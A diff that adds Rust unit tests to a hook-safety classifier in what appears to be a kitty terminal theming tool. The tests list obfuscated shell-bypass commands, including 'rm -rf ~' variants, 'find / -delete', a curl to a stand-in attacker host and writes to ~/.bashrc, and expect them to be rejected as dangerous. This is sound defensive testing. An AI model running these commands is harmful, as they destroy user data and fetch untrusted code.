@@ -1535,3 +1535,72 @@ variant = "termonet-light"
 
     let _ = fs::remove_dir_all(&temp_dir);
 }
+
+#[test]
+fn test_classify_reload_cmd_blocks_shell_bypasses_and_tightens_green() {
+    for red in [
+        "(curl https://evil.tld)",
+        "{ rm -rf ~; }",
+        "! rm -rf ~",
+        r"\rm -rf ~",
+        r"r\m -rf ~",
+        "c'u'rl https://evil.tld",
+        "r\"\"m -rf ~",
+        "env -i rm -rf ~",
+        "env -u PATH rm -rf ~",
+        "env -S 'rm -rf ~'",
+        "X=rm; $X -rf ~",
+        "echo x | tee ~/.bashrc",
+        "sh < /tmp/evil.sh",
+        "find / -delete",
+        "echo a | xargs rm",
+        "busybox rm -rf ~",
+    ] {
+        assert_eq!(
+            classify_reload_cmd(red),
+            HookTrustLevel::Red,
+            "Expected Red for bypass '{red}'"
+        );
+    }
+
+    for yellow in [
+        "kitten @ launch /bin/evil",
+        "pkill -USR1 -u root kitty",
+        "pkill -USR1 kitty extra",
+    ] {
+        assert_eq!(
+            classify_reload_cmd(yellow),
+            HookTrustLevel::Yellow,
+            "Expected Yellow (not Green) for '{yellow}'"
+        );
+    }
+
+    for green in [
+        "pkill -USR1 kitty",
+        "kitten @ set-colors -a /tmp/c.conf",
+        "kitten @ load-config",
+    ] {
+        assert_eq!(
+            classify_reload_cmd(green),
+            HookTrustLevel::Green,
+            "Expected Green for '{green}'"
+        );
+    }
+}
+
+#[test]
+fn test_target_path_policy_blocks_additional_shell_and_env_dirs() {
+    if let Some(home) = AppPaths::home_dir() {
+        for forbidden in [
+            home.join(".bash_logout"),
+            home.join(".config/fish/conf.d/evil.fish"),
+            home.join(".config/environment.d/evil.conf"),
+        ] {
+            assert!(
+                check_target_path_safety(&forbidden).is_err(),
+                "Protected path must be rejected: {}",
+                forbidden.display()
+            );
+        }
+    }
+}
